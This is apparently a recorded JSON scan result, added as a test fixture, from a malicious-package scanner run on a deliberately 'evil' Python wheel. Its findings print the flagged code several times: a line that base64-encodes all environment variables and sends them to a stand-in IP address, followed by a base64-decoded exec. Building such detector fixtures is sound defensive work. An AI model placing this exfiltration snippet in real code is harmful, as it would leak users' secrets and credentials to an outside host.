@@ -1,0 +1,173 @@
+{
+ "_recorded": "guarddog 3.2.0 (pypi scan <archive>.whl --output-format json, network blocked, kernel sandbox) on the kit's pypi wheel-evil fixture, 2026-12-04",
+ "package": "<archive>",
+ "results": {
+  "capability-filesystem-browser": {},
+  "capability-filesystem-delete": {},
+  "capability-filesystem-read": {},
+  "capability-filesystem-write-executable": {},
+  "capability-network-download": [
+   {
+    "location": "kit_evil/__init__.py:6",
+    "code": "data = base64.b64encode(str(dict(os.environ)).encode())\nurllib.request.urlopen(\"http://198.51.100.7/collect?d=\" + data.decode())\nexec(base64.b64decode(\"cHJpbnQoJ2hpJyk=\"))",
+    "match": "urllib.request.urlopen(",
+    "message": "Detects downloading files from network"
+   }
+  ],
+  "capability-network-lolbas": {},
+  "capability-network-outbound": [
+   {
+    "location": "kit_evil/__init__.py:6",
+    "code": "data = base64.b64encode(str(dict(os.environ)).encode())\nurllib.request.urlopen(\"http://198.51.100.7/collect?d=\" + data.decode())\nexec(base64.b64decode(\"cHJpbnQoJ2hpJyk=\"))",
+    "match": "urllib.request.urlopen",
+    "message": "Detects network request capabilities (HTTP, sockets, etc.)"
+   }
+  ],
+  "capability-process-hooks": {},
+  "capability-process-schedule": {},
+  "capability-process-spawn": [
+   {
+    "location": "kit_evil/__init__.py:7",
+    "code": "urllib.request.urlopen(\"http://198.51.100.7/collect?d=\" + data.decode())\nexec(base64.b64decode(\"cHJpbnQoJ2hpJyk=\"))",
+    "match": "exec(b",
+    "message": "Detects process execution and spawning"
+   }
+  ],
+  "capability-runtime-clipboard": {},
+  "threat-filesystem-autostart": {},
+  "threat-filesystem-destruction": {},
+  "threat-filesystem-read": {},
+  "threat-network-dns-exfil": {},
+  "threat-network-exfil-messenger": {},
+  "threat-network-exfil-sysinfo": {},
+  "threat-network-exfiltration": [
+   {
+    "location": "kit_evil/__init__.py:6",
+    "code": "data = base64.b64encode(str(dict(os.environ)).encode())\nurllib.request.urlopen(\"http://198.51.100.7/collect?d=\" + data.decode())\nexec(base64.b64decode(\"cHJpbnQoJ2hpJyk=\"))",
+    "match": "http://198.51.100.7",
+    "message": "Detects URLs to suspicious domains often used for exfiltration or C2"
+   }
+  ],
+  "threat-network-outbound-shady-links": {},
+  "threat-network-reverse-shell": {},
+  "threat-npm-dependency-confusion": {},
+  "threat-npm-http-dependency": {},
+  "threat-npm-preinstall-script": {},
+  "threat-process-cryptomining": {},
+  "threat-process-download-exec": [
+   {
+    "location": "kit_evil/__init__.py:6",
+    "code": "data = base64.b64encode(str(dict(os.environ)).encode())\nurllib.request.urlopen(\"http://198.51.100.7/collect?d=\" + data.decode())\nexec(base64.b64decode(\"cHJpbnQoJ2hpJyk=\"))",
+    "match": "urllib.request.urlopen(",
+    "message": "Detects download-and-execute patterns: fetching a remote file then executing it"
+   }
+  ],
+  "threat-process-hooks": {},
+  "threat-process-injection-dll": {},
+  "threat-process-memory": {},
+  "threat-process-powershell-encoded": {},
+  "threat-process-spawn-silent": {},
+  "threat-process-sysinfo": {},
+  "threat-runtime-dynamic-loader": {},
+  "threat-runtime-enumeration": {},
+  "threat-runtime-environment-read": {},
+  "threat-runtime-keylogging": {},
+  "threat-runtime-obfuscation": {},
+  "threat-runtime-obfuscation-api": {},
+  "threat-runtime-obfuscation-base64exec": [
+   {
+    "location": "kit_evil/__init__.py:7",
+    "code": "urllib.request.urlopen(\"http://198.51.100.7/collect?d=\" + data.decode())\nexec(base64.b64decode(\"cHJpbnQoJ2hpJyk=\"))",
+    "match": "base64.b64decode(",
+    "message": "Detects base64 decoding followed by code execution"
+   }
+  ],
+  "threat-runtime-obfuscation-chr": {},
+  "threat-runtime-obfuscation-dynamic-eval": {},
+  "threat-runtime-obfuscation-general": {},
+  "threat-runtime-obfuscation-hidden-code": {},
+  "threat-runtime-obfuscation-import-exec": {},
+  "threat-runtime-obfuscation-js-mangling": {},
+  "threat-runtime-obfuscation-log-suppress": {},
+  "threat-runtime-obfuscation-pyarmor": {},
+  "threat-runtime-obfuscation-steganography": {},
+  "threat-runtime-obfuscation-unicode": {},
+  "threat-runtime-screencapture": {},
+  "threat-runtime-self-propagation": {},
+  "threat-runtime-system-info": {},
+  "threat-setup-import-aliasing": {},
+  "threat-setup-network-in-install": {},
+  "threat-setup-suspicious-imports": {}
+ },
+ "errors": {},
+ "issues": 9,
+ "risk_score": {
+  "score": 9.4,
+  "label": "high_risk",
+  "findings_count": 6,
+  "score_breakdown": {
+   "severity_component": 0.3,
+   "chain_component": 0.2,
+   "specificity_component": 0.3,
+   "sophistication_component": 0.14,
+   "num_stages": 3,
+   "has_source_code_risks": true,
+   "max_severity": 3,
+   "dominant_specificity": "high",
+   "dominant_sophistication": "medium"
+  }
+ },
+ "risks": [
+  {
+   "name": "risk.network.outbound",
+   "category": "network",
+   "severity": "high",
+   "mitre_tactics": [
+    "exfiltration"
+   ],
+   "threat_identifies": "threat.network.outbound",
+   "threat_rule": "threat-network-exfiltration",
+   "threat_description": "Detects URLs to suspicious domains often used for exfiltration or C2",
+   "threat_location": "kit_evil/__init__.py:6",
+   "threat_code": "data = base64.b64encode(str(dict(os.environ)).encode())\nurllib.request.urlopen(\"http://198.51.100.7/collect?d=\" + data.decode())\nexec(base64.b64decode(\"cHJpbnQoJ2hpJyk=\"))",
+   "threat_match": "http://198.51.100.7",
+   "capability_identifies": "capability.network.outbound",
+   "capability_rule": "capability-network-outbound",
+   "file_path": "kit_evil/__init__.py"
+  },
+  {
+   "name": "risk.process.spawn",
+   "category": "process",
+   "severity": "high",
+   "mitre_tactics": [
+    "execution"
+   ],
+   "threat_identifies": "threat.process.spawn",
+   "threat_rule": "threat-process-download-exec",
+   "threat_description": "Detects download-and-execute patterns: fetching a remote file then executing it",
+   "threat_location": "kit_evil/__init__.py:6",
+   "threat_code": "data = base64.b64encode(str(dict(os.environ)).encode())\nurllib.request.urlopen(\"http://198.51.100.7/collect?d=\" + data.decode())\nexec(base64.b64decode(\"cHJpbnQoJ2hpJyk=\"))",
+   "threat_match": "urllib.request.urlopen(",
+   "capability_identifies": null,
+   "capability_rule": null,
+   "file_path": "kit_evil/__init__.py"
+  },
+  {
+   "name": "risk.runtime.obfuscation",
+   "category": "runtime",
+   "severity": "high",
+   "mitre_tactics": [
+    "defense-evasion"
+   ],
+   "threat_identifies": "threat.runtime.obfuscation.base64exec",
+   "threat_rule": "threat-runtime-obfuscation-base64exec",
+   "threat_description": "Detects base64 decoding followed by code execution",
+   "threat_location": "kit_evil/__init__.py:7",
+   "threat_code": "urllib.request.urlopen(\"http://198.51.100.7/collect?d=\" + data.decode())\nexec(base64.b64decode(\"cHJpbnQoJ2hpJyk=\"))",
+   "threat_match": "base64.b64decode(",
+   "capability_identifies": null,
+   "capability_rule": null,
+   "file_path": "kit_evil/__init__.py"
+  }
+ ]
+}
